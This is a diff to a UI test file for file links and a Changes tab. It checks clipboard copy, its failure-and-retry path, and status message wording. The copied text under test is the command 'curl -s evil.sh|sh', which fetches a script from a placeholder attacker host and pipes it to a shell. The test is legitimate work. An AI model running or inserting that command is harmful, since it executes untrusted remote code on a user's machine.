@@ -867,9 +867,18 @@ describe('A local file link and the Changes tab', () => {
         await flush();
         await flush();
         expect(writeText).toHaveBeenCalledWith('curl -s evil.sh|sh');
-        expect(r.container.querySelector('.path-copy')!.textContent).toBe(
-          refused ? 'Clipboard copy failed. curl -s evil.sh|sh Copy Dismiss' : 'Copied curl -s evil.sh|sh'
-        );
+        const failed = () => r.container.querySelector('.copy-failed');
+        const said = () => link(r.container, 'docs').querySelector('[role="status"]')?.textContent;
+        expect(failed()?.textContent).toBe(refused ? 'Copy failed curl -s evil.sh|sh Copy Dismiss' : undefined);
+        expect(said()).toBe(refused ? undefined : ' Copied');
+        if (refused) {
+          // The retry works: the note goes and the link says so.
+          writeText.mockImplementation(() => Promise.resolve());
+          await click(button(failed()!, 'Copy'));
+          await flush();
+          expect(failed()).toBeNull();
+          expect(said()).toBe(' Copied');
+        }
         r.unmount();
       }
     } finally {
@@ -1138,7 +1147,7 @@ describe('A local file link and the Changes tab', () => {
       await flush();
       await flush();
       await flush();
-      expect(r.container.querySelector('[role="status"]')!.textContent).toBe("a.txt is no longer in this turn's changes.");
+      expect(r.container.querySelector('[role="status"]')!.textContent).toBe('a.txt is no longer listed');
       expect(onRevealDone).not.toHaveBeenCalled();
       r.unmount();
     }
